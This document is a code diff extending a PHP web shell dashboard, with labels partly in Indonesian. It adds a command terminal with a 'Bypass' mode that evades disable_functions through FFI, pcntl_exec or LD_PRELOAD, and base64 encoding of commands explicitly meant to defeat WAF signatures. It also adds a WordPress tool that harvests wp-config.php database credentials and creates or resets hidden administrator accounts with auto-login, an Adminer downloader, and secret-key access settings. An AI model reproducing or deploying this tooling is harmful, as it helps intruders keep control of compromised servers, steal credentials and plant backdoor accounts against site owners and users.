         <input type="hidden" name="file_name" value="<?=htmlspecialchars($edit_file)?>">
+        <input type="hidden" name="fc_payload" id="editorPayload">
         <textarea name="file_content" class="field" id="editorArea" onkeydown="editorTab(event)"><?=htmlspecialchars($edit_content)?></textarea>
         <div style="margin-top:10px;display:flex;gap:8px;flex-wrap:wrap;align-items:center">
           <button type="submit" name="save_file" class="btn btn-save"><i class="fa-solid fa-floppy-disk"></i> <?=$t['save']?></button>
@@ -1969,20 +2543,38 @@ th i{color:#ffc42e}
         <span><i class="fa-solid fa-folder"></i> <?=htmlspecialchars($current_dir)?></span>
         <span><i class="fa-brands fa-php"></i> PHP <?=PHP_VERSION?></span>
         <?php
-        $shell_disabled=(!function_exists('shell_exec')||in_array('shell_exec',array_map('trim',explode(',',ini_get('disable_functions')))));
-        if($shell_disabled) echo '<span style="color:var(--r)"><i class="fa-solid fa-lock"></i> '.$t['shell_disabled'].'</span>';
-        else echo '<span style="color:var(--g)"><i class="fa-solid fa-circle-check"></i> '.$t['shell_enabled'].'</span>';
+        $apc_runners = apc_available_runners();
+        $apc_dis     = apc_disabled_functions();
+        $apc_bp      = apc_bypass_vectors();
+        if(empty($apc_runners)) echo '<span style="color:var(--r)"><i class="fa-solid fa-lock"></i> '.$t['shell_disabled'].'</span>';
+        else echo '<span style="color:var(--g)"><i class="fa-solid fa-circle-check"></i> runner: '.htmlspecialchars(implode(' → ',$apc_runners)).'</span>';
+        echo '<span><i class="fa-solid fa-ban"></i> disable_functions: '.($apc_dis?htmlspecialchars(implode(', ',$apc_dis)):'none').'</span>';
+        if($apc_bp) echo '<span style="color:var(--o)"><i class="fa-solid fa-unlock-keyhole"></i> bypass: '.htmlspecialchars(implode(' · ',$apc_bp)).'</span>';
+        else echo '<span style="color:var(--mute)"><i class="fa-solid fa-unlock-keyhole"></i> bypass: n/a</span>';
         ?>
       </div>
-      <form method="post" action="?dir=<?=$eDir?>&tab=terminal<?=$lp?>" id="termForm">
-        <div style="display:flex;gap:9px;align-items:center">
+      <form method="post" action="?dir=<?=$eDir?>&tab=terminal<?=$lp?>" id="termForm" onsubmit="return termSubmit(this)">
+        <input type="hidden" name="c_payload" id="cmdPayload">
+        <div style="display:flex;gap:9px;align-items:center;flex-wrap:wrap">
           <span style="font-family:'Fira Code',monospace;font-size:.88rem;color:var(--g);flex-shrink:0">$</span>
-          <input type="text" name="cmd_input" id="cmdInput" class="field-sm" placeholder="<?=$t['cmd_ph']?>" value="<?=htmlspecialchars($cmd_input_val)?>" autocomplete="off" spellcheck="false" style="flex:1">
+          <input type="text" name="cmd_input" id="cmdInput" class="field-sm" placeholder="<?=$t['cmd_ph']?>" value="<?=htmlspecialchars($cmd_input_val)?>" autocomplete="off" spellcheck="false" style="flex:1;min-width:200px">
           <button type="submit" name="run_cmd" class="btn btn-v"><i class="fa-solid fa-play"></i> <?=$t['run']?></button>
+          <button type="submit" name="run_bypass" class="btn btn-o" title="paksa lewat FFI / pcntl_exec / LD_PRELOAD"><i class="fa-solid fa-unlock-keyhole"></i> Bypass</button>
+        </div>
+        <div style="display:flex;gap:9px;align-items:center;flex-wrap:wrap;margin-top:7px">
+          <span style="font-size:.68rem;color:var(--mute);white-space:nowrap">LD_PRELOAD .so</span>
+          <input type="text" name="ld_so" class="field-sm" style="flex:1;max-width:340px" placeholder="/tmp/apc.so — opsional, untuk vektor mail()+LD_PRELOAD" value="<?=htmlspecialchars((string)($cmd_ldso ?? ''))?>">
+          <span style="font-size:.66rem;color:var(--mute)">perintah dikirim base64 (anti-signature WAF)</span>
         </div>
       </form>
       <?php if($cmd_output!==''):?>
       <div class="terminal-wrap"><span class="tprompt">$ <?=htmlspecialchars($cmd_input_val)?></span><div class="tout"><?=htmlspecialchars($cmd_output)?></div></div>
+      <div class="editor-meta">
+        <span><i class="fa-solid fa-gears"></i> runner: <strong style="color:var(--c2)"><?=$cmd_runner!==''?htmlspecialchars($cmd_runner):'—'?></strong></span>
+        <span><i class="fa-solid fa-right-left"></i> exit: <strong style="color:var(--c2)"><?=$cmd_code===null?'—':$cmd_code?></strong></span>
+        <span><i class="fa-solid fa-sliders"></i> mode: <?=$cmd_mode!==''?htmlspecialchars($cmd_mode):'—'?></span>
+        <span><i class="fa-solid fa-list-check"></i> tried: <?=htmlspecialchars($cmd_tried)?></span>
+      </div>
       <?php else:?>
       <div style="font-size:.75rem;color:var(--mute);text-align:center;padding:18px;border:1px dashed var(--b2);border-radius:var(--rads)"><i class="fa-solid fa-terminal" style="margin-right:5px;color:var(--b3)"></i><?=$t['output_here']?></div>
       <?php endif;?>
@@ -2100,6 +2692,27 @@ th i{color:#ffc42e}
         <div class="tool-card-title"><?=$t['tool_timestamp']?></div>
       </div>
       <div class="tool-card-desc"><?=$t['tool_timestamp_desc']?></div>
+    </div>
+    <div class="tool-card" onclick="toggleToolPanel('tool-wpadmin')">
+      <div class="tool-card-header">
+        <div class="tool-card-icon" style="background:rgba(35,120,200,.16);color:#6ab0f3"><i class="fa-brands fa-wordpress"></i></div>
+        <div class="tool-card-title"><?=$t['tool_wpadmin']?></div>
+      </div>
+      <div class="tool-card-desc"><?=$t['tool_wpadmin_desc']?></div>
+    </div>
+    <div class="tool-card" onclick="toggleToolPanel('tool-adminer')">
+      <div class="tool-card-header">
+        <div class="tool-card-icon" style="background:rgba(120,200,140,.14);color:#7fd6a0"><i class="fa-solid fa-table-columns"></i></div>
+        <div class="tool-card-title"><?=$t['tool_adminer']?></div>
+      </div>
+      <div class="tool-card-desc"><?=$t['tool_adminer_desc']?></div>
+    </div>
+    <div class="tool-card" onclick="toggleToolPanel('tool-settings')">
+      <div class="tool-card-header">
+        <div class="tool-card-icon" style="background:rgba(230,17,44,.14);color:var(--v2)"><i class="fa-solid fa-sliders"></i></div>
+        <div class="tool-card-title"><?=$t['tool_settings']?></div>
+      </div>
+      <div class="tool-card-desc"><?=$t['tool_settings_desc']?></div>
     </div>
   </div>
 
@@ -2479,6 +3092,169 @@ th i{color:#ffc42e}
         <div>
           <div style="font-size:.72rem;color:var(--dim);margin:10px 0 5px 0;display:flex;align-items:center;gap:7px"><?=$t['result']?> <button class="copy-btn" onclick="copyText('tsResult')">copy</button></div>
           <div class="tool-result" id="tsResult">—</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- TOOL: WP ADMIN -->
+  <?php
+  $wpScan  = $_SESSION['apc_wp_scan']  ?? null; unset($_SESSION['apc_wp_scan']);
+  $wpFlash = $_SESSION['apc_wp_flash'] ?? null; unset($_SESSION['apc_wp_flash']);
+  $apcNewKey = $_SESSION['apc_newkey'] ?? null; unset($_SESSION['apc_newkey']);
+  $wpOpen  = ($wpScan || $wpFlash) ? ' active' : '';
+  $wpHintBase  = $wpScan['base'] ?? (string)($_SERVER['DOCUMENT_ROOT'] ?? $current_dir);
+  $wpDefPass   = 'Ap3' . mt_rand(10000, 99999) . '!g';
+  $wpFlashSite = '';
+  if (is_array($wpFlash)) {
+      $wpFlashSite = !empty($wpFlash['siteurl'])
+          ? rtrim((string)$wpFlash['siteurl'], '/')
+          : 'http://' . (string)($_SERVER['HTTP_HOST'] ?? 'localhost');
+  }
+  $apcAdminerPath = $current_dir . DIRECTORY_SEPARATOR . 'adminer.php';
+  $apcAdminerHere = is_file($apcAdminerPath);
+  ?>
+  <div id="tool-wpadmin" class="tool-panel<?=$wpOpen?>">
+    <div class="tool-section">
+      <div class="tool-section-hdr"><div class="panel-hdr-icon"><i class="fa-brands fa-wordpress"></i></div><span class="panel-hdr-title"><?=$t['tool_wpadmin']?></span></div>
+      <div class="tool-section-body">
+        <?php if(is_array($wpFlash)): ?>
+          <?php if(!empty($wpFlash['ok'])): ?>
+          <div style="background:rgba(120,200,140,.1);border:1px solid rgba(120,200,140,.35);border-radius:var(--rads);padding:12px 14px;display:flex;flex-direction:column;gap:9px">
+            <div style="color:#7fd6a0;font-weight:700;font-size:.8rem"><i class="fa-solid fa-circle-check"></i>
+              <?=!empty($wpFlash['created']) ? 'Administrator baru dibuat' : 'Password administrator direset'?> — user ID <?=$wpFlash['uid']?>
+            </div>
+            <div style="font-family:'Fira Code',monospace;font-size:.76rem;color:var(--c2)">
+              user: <strong><?=htmlspecialchars((string)$wpFlash['login'])?></strong> &nbsp;·&nbsp; pass: <strong><?=htmlspecialchars((string)$wpFlash['pass'])?></strong>
+            </div>
+            <div style="display:flex;gap:8px;flex-wrap:wrap;align-items:center">
+              <form method="post" action="<?=htmlspecialchars($wpFlashSite)?>/wp-login.php" target="_blank" style="margin:0">
+                <input type="hidden" name="log" value="<?=htmlspecialchars((string)$wpFlash['login'])?>">
+                <input type="hidden" name="pwd" value="<?=htmlspecialchars((string)$wpFlash['pass'])?>">
+                <input type="hidden" name="wp-submit" value="Log In">
+                <input type="hidden" name="redirect_to" value="<?=htmlspecialchars($wpFlashSite)?>/wp-admin/">
+                <input type="hidden" name="testcookie" value="1">
+                <button type="submit" class="btn btn-v"><i class="fa-solid fa-right-to-bracket"></i> Auto-login wp-admin</button>
+              </form>
+              <a class="btn btn-ghost" href="<?=htmlspecialchars($wpFlashSite)?>/wp-admin/" target="_blank"><i class="fa-solid fa-gauge-high"></i> wp-admin</a>
+              <span style="font-size:.68rem;color:var(--mute);font-family:'Fira Code',monospace"><?=htmlspecialchars($wpFlashSite)?></span>
+            </div>
+          </div>
+          <?php else: ?>
+          <div style="background:rgba(255,43,58,.1);border:1px solid rgba(255,43,58,.35);border-radius:var(--rads);padding:12px 14px;font-size:.78rem;color:#ff9a9a;word-break:break-word">
+            <i class="fa-solid fa-circle-xmark"></i> <?=htmlspecialchars((string)($wpFlash['msg'] ?? 'gagal'))?>
+          </div>
+          <?php endif; ?>
+        <?php endif; ?>
+
+        <form method="post" action="?dir=<?=$eDir?>&tab=tools<?=$lp?>">
+          <div class="tool-row">
+            <span class="tool-label"><?=$lang==='id'?'Base path':'Base path'?></span>
+            <input type="text" name="wp_base" class="field-sm" style="flex:1" value="<?=htmlspecialchars((string)$wpHintBase)?>" placeholder="<?=htmlspecialchars((string)($_SERVER['DOCUMENT_ROOT'] ?? '/home'))?>">
+            <button type="submit" name="wp_scan" value="1" class="btn btn-v"><i class="fa-solid fa-magnifying-glass"></i> Scan</button>
+          </div>
+        </form>
+        <div style="font-size:.7rem;color:var(--mute)">
+          <i class="fa-solid fa-circle-info" style="color:var(--v2)"></i>
+          <?=$lang==='id'?'Scan rekursif (max depth 6) untuk wp-config.php, lalu buat / reset administrator via PDO MySQL.':'Recursive scan (max depth 6) for wp-config.php, then create / reset an administrator over PDO MySQL.'?>
+        </div>
+
+        <?php if(is_array($wpScan)): ?>
+          <div style="font-size:.76rem;color:var(--dim)">
+            <strong style="color:var(--c2)"><?=count($wpScan['found'])?></strong> wp-config.php —
+            <code style="color:var(--c2)"><?=htmlspecialchars((string)$wpScan['base'])?></code>
+          </div>
+          <?php if(empty($wpScan['found'])): ?>
+          <div style="font-size:.78rem;color:var(--mute);padding:10px 0">
+            <i class="fa-solid fa-circle-xmark" style="color:var(--r)"></i>
+            <?=$lang==='id'?'Tidak ada wp-config.php. Coba base path lain (mis. /home, /var/www, C:/laragon/www).':'No wp-config.php. Try another base path (e.g. /home, /var/www).'?>
+          </div>
+          <?php else: ?>
+            <?php foreach(array_slice($wpScan['found'], 0, 25) as $cf): $ci = apc_wp_parse_config($cf); ?>
+            <div style="background:var(--bg);border:1px solid var(--b2);border-radius:var(--rads);padding:12px 14px;display:flex;flex-direction:column;gap:9px">
+              <div style="font-family:'Fira Code',monospace;font-size:.72rem;color:var(--c2);word-break:break-all"><i class="fa-brands fa-wordpress" style="color:#6ab0f3"></i> <?=htmlspecialchars((string)$cf)?></div>
+              <?php if(is_array($ci)): ?>
+              <div style="font-size:.72rem;color:var(--dim);display:flex;gap:14px;flex-wrap:wrap">
+                <span>DB: <strong style="color:var(--txt)"><?=htmlspecialchars((string)$ci['name'])?></strong></span>
+                <span>User: <strong style="color:var(--txt)"><?=htmlspecialchars((string)$ci['user'])?></strong></span>
+                <span>Host: <strong style="color:var(--txt)"><?=htmlspecialchars((string)$ci['host'])?></strong></span>
+                <span>Prefix: <strong style="color:var(--txt)"><?=htmlspecialchars((string)$ci['prefix'])?></strong></span>
+              </div>
+              <form method="post" action="?dir=<?=$eDir?>&tab=tools<?=$lp?>" style="display:flex;gap:8px;flex-wrap:wrap;align-items:center">
+                <input type="hidden" name="wp_conf" value="<?=htmlspecialchars((string)$cf)?>">
+                <input type="text" name="wp_login" class="field-sm" style="flex:1;min-width:110px" value="admin" placeholder="username">
+                <input type="text" name="wp_pass" class="field-sm" style="flex:1;min-width:130px" value="<?=htmlspecialchars($wpDefPass)?>" placeholder="password">
+                <input type="text" name="wp_email" class="field-sm" style="flex:1;min-width:140px" value="" placeholder="email (opsional)">
+                <button type="submit" name="wp_make_admin" value="1" class="btn btn-v"><i class="fa-brands fa-wordpress"></i> <?=$lang==='id'?'Buat / Reset Admin':'Create / Reset Admin'?></button>
+              </form>
+              <?php else: ?>
+              <div style="font-size:.74rem;color:#ff9a9a">wp-config.php tidak bisa dibaca (permission).</div>
+              <?php endif; ?>
+            </div>
+            <?php endforeach; ?>
+            <?php if(count($wpScan['found']) > 25): ?>
+            <div style="font-size:.72rem;color:var(--mute)">… <?=count($wpScan['found']) - 25?> <?=$lang==='id'?'lainnya tidak ditampilkan':'more not shown'?></div>
+            <?php endif; ?>
+          <?php endif; ?>
+        <?php endif; ?>
+      </div>
+    </div>
+  </div>
+
+  <!-- TOOL: ADMINER -->
+  <div id="tool-adminer" class="tool-panel">
+    <div class="tool-section">
+      <div class="tool-section-hdr"><div class="panel-hdr-icon"><i class="fa-solid fa-table-columns"></i></div><span class="panel-hdr-title"><?=$t['tool_adminer']?></span></div>
+      <div class="tool-section-body">
+        <div style="font-size:.78rem;color:var(--dim)">
+          <?=$lang==='id'
+            ? 'Dashboard ini mengunduh <code style="color:var(--c2)">adminer.php</code> (single file) ke folder aktif lalu membukanya. File dilindungi guard session — hanya bisa dibuka kalau sudah login di dashboard ini.'
+            : 'This dashboard downloads <code style="color:var(--c2)">adminer.php</code> (single file) into the current folder and opens it. The file is session-guarded — only reachable when logged in here.'?>
+        </div>
+        <div class="editor-meta">
+          <span><i class="fa-solid fa-folder"></i> <?=htmlspecialchars($current_dir)?></span>
+          <span><i class="fa-solid fa-database"></i> <?=$apcAdminerHere ? '<strong style="color:var(--g)">adminer.php ADA</strong>' : 'adminer.php belum ada'?></span>
+          <span><i class="fa-brands fa-php"></i> curl: <?=apc_func_ok('curl_exec') ? 'ok' : 'n/a'?></span>
+          <span><i class="fa-solid fa-file-arrow-down"></i> allow_url_fopen: <?=@ini_get('allow_url_fopen') ? 'on' : 'off'?></span>
+        </div>
+        <div style="display:flex;gap:8px;flex-wrap:wrap">
+          <a class="btn btn-v" href="?dir=<?=$eDir?>&tab=tools&adminer=1<?=$lp?>"><i class="fa-solid fa-database"></i> <?=$apcAdminerHere ? ($lang==='id'?'Buka Adminer':'Open Adminer') : ($lang==='id'?'Download & Buka Adminer':'Download & Open Adminer')?></a>
+          <?php if($apcAdminerHere): ?>
+          <a class="btn btn-r" href="?dir=<?=$eDir?>&tab=tools&adminer_del=1<?=$lp?>"><i class="fa-solid fa-trash"></i> <?=$lang==='id'?'Hapus adminer.php':'Delete adminer.php'?></a>
+          <?php endif; ?>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- TOOL: SETTINGS AKSES -->
+  <div id="tool-settings" class="tool-panel<?=$apcNewKey ? ' active' : ''?>">
+    <div class="tool-section">
+      <div class="tool-section-hdr"><div class="panel-hdr-icon"><i class="fa-solid fa-sliders"></i></div><span class="panel-hdr-title"><?=$t['tool_settings']?></span></div>
+      <div class="tool-section-body">
+        <?php if($apcNewKey): ?>
+        <div style="background:rgba(120,200,140,.1);border:1px solid rgba(120,200,140,.35);border-radius:var(--rads);padding:12px 14px;font-size:.8rem;color:#7fd6a0">
+          <i class="fa-solid fa-circle-check"></i> <?=$lang==='id'?'Kunci baru aktif.':'New key active.'?>
+          <div style="font-family:'Fira Code',monospace;color:var(--c2);margin-top:6px;word-break:break-all">index.php?<?=htmlspecialchars((string)$apcNewKey)?></div>
+        </div>
+        <?php endif; ?>
+        <div class="editor-meta">
+          <span><i class="fa-solid fa-key"></i> mode: GET key + md5</span>
+          <span><i class="fa-solid fa-fingerprint"></i> hash: <code><?=htmlspecialchars((string)$valid_hash)?></code></span>
+          <span><i class="fa-solid fa-file-shield"></i> index.php writable: <?=is_writable(APC_BASE_FILE) ? '<strong style="color:var(--g)">ya</strong>' : '<strong style="color:var(--r)">tidak</strong>'?></span>
+        </div>
+        <form method="post" action="?dir=<?=$eDir?>&tab=tools<?=$lp?>">
+          <div class="tool-row">
+            <span class="tool-label"><?=$lang==='id'?'Kunci baru':'New key'?></span>
+            <input type="text" name="access_key" class="field-sm" style="flex:1" placeholder="<?=$lang==='id'?'mis. rahasia2026':'e.g. mysecret2026'?>" autocomplete="off">
+            <button type="submit" name="save_access_key" value="1" class="btn btn-v"><i class="fa-solid fa-floppy-disk"></i> <?=$t['save']?></button>
+          </div>
+        </form>
+        <div style="font-size:.7rem;color:var(--mute)">
+          <i class="fa-solid fa-triangle-exclamation" style="color:var(--y)"></i>
+          <?=$lang==='id'
+            ? 'Setelah disimpan, akses jadi <code>index.php?KUNCI</code>. Catat dulu — kalau lupa, edit $valid_hash manual di file.'
+            : 'After saving, access becomes <code>index.php?KEY</code>. Write it down — if you forget it, edit $valid_hash manually in the file.'?>
         </div>
       </div>
     </div>
@@ -3069,6 +3845,36 @@ function handleZipChange(input){
     if(e.dataTransfer&&e.dataTransfer.files&&e.dataTransfer.files.length&&inp){inp.files=e.dataTransfer.files;handleZipChange(inp);}
   });
 })();
+
+// ── ANTI-WAF: payload dikirim base64 (UTF-8 safe) ──
+function b64enc(str){
+  try{
+    const bytes=new TextEncoder().encode(str);
+    let bin='';
+    for(let i=0;i<bytes.length;i++) bin+=String.fromCharCode(bytes[i]);
+    return btoa(bin);
+  }catch(e){ return ''; }
+}
+function termSubmit(form){
+  const inp=document.getElementById('cmdInput');
+  const hp=document.getElementById('cmdPayload');
+  if(!inp||!hp) return true;
+  const val=inp.value||'';
+  if(val.trim()===''){ hp.value=''; return true; }
+  hp.value='b64:'+b64enc(val);
+  inp.value='';          // command tidak terkirim plain
+  return true;
+}
+function editorSubmit(form){
+  const ta=document.getElementById('editorArea');
+  const hp=document.getElementById('editorPayload');
+  if(!ta||!hp) return true;
+  if(ta.value.length>524288) return true;   // >512KB → kirim apa adanya (hindari post_max_size)
+  hp.value='b64:'+b64enc(ta.value);
+  ta.value='';
+  ta.disabled=true;
+  return true;
+}
 
 document.addEventListener('DOMContentLoaded',()=>{buildCron();calcChmod();});
 </script>
